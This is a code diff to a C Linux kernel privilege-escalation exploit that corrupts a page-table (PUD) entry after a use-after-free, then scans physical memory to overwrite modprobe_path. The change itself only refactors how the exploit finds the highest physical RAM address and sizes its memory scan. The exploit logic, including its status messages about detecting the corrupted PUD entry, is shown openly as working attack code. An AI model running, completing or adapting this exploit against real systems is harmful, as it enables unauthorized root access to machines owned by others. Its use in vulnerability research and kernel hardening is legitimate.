@@ -139,12 +139,15 @@ int act(int act_fd, int code, int n, char *args)
  *  - change modprobe_path using the overwritten page table
  */
 
-#define GIB (1ULL << 30)
-
-unsigned int get_max_phys_gib(void)
+/*
+ * This function returns the maximum RAM physical address on the system or 0 in case of failure.
+ * The address is extracted from the memory map provided by the firmware.
+ * The address is inclusive (see Documentation/ABI/testing/sysfs-firmware-memmap for more info).
+ */
+unsigned long get_max_ram_phys_addr(void)
 {
-	unsigned long long max_addr = 0;
-	unsigned long long addr = 0;
+	unsigned long max_addr = 0;
+	unsigned long addr = 0;
 	char buf[32] = { 0 };
 	char path[64] = { 0 };
 	ssize_t bytes = 0;
@@ -185,7 +188,7 @@ unsigned int get_max_phys_gib(void)
 		}
 
 		buf[bytes] = 0;
-		if (sscanf(buf, "%llx", &addr) != 1) {
+		if (sscanf(buf, "%lx", &addr) != 1) {
 			printf("[-] invalid memmap end address\n");
 			return 0;
 		}
@@ -199,8 +202,7 @@ unsigned int get_max_phys_gib(void)
 		return 0;
 	}
 
-	/* Firmware memmap end addresses are inclusive. */
-	return max_addr / GIB + 1;
+	return max_addr;
 }
 
 /* clang-format off */
@@ -609,15 +611,15 @@ int main(void)
 	long reserved_from_n = 0;
 	long uaf_n = 0;
 	unsigned long phys_addr = 0;
-	int huge_pages_n = 0;
+	unsigned long max_ram_phys_addr = 0;
 
 	printf("begin as: uid=%d, euid=%d\n", getuid(), geteuid());
 
-	huge_pages_n = get_max_phys_gib();
-	if (!huge_pages_n)
+	max_ram_phys_addr = get_max_ram_phys_addr();
+	if (!max_ram_phys_addr)
 		goto end;
 
-	printf("[!] physical RAM upper bound: %d GiB\n", huge_pages_n);
+	printf("[!] maximum RAM physical address: 0x%lx\n", max_ram_phys_addr);
 
 	ret = prepare_page_tables();
 	if (ret == EXIT_FAILURE)
@@ -770,7 +772,7 @@ int main(void)
 			continue;
 
 		printf("[+] corrupted PUD entry is detected, now search modprobe_path\n");
-		for (j = 0; j < huge_pages_n; j++) {
+		for (j = 0; j < max_ram_phys_addr / PUD_SIZE + 1; j++) {
 			/* Initially, PUD entry points to the first GiB of physical memory */
 			if (j != 0) {
 				/* Let's try the next GiB of physical memory */
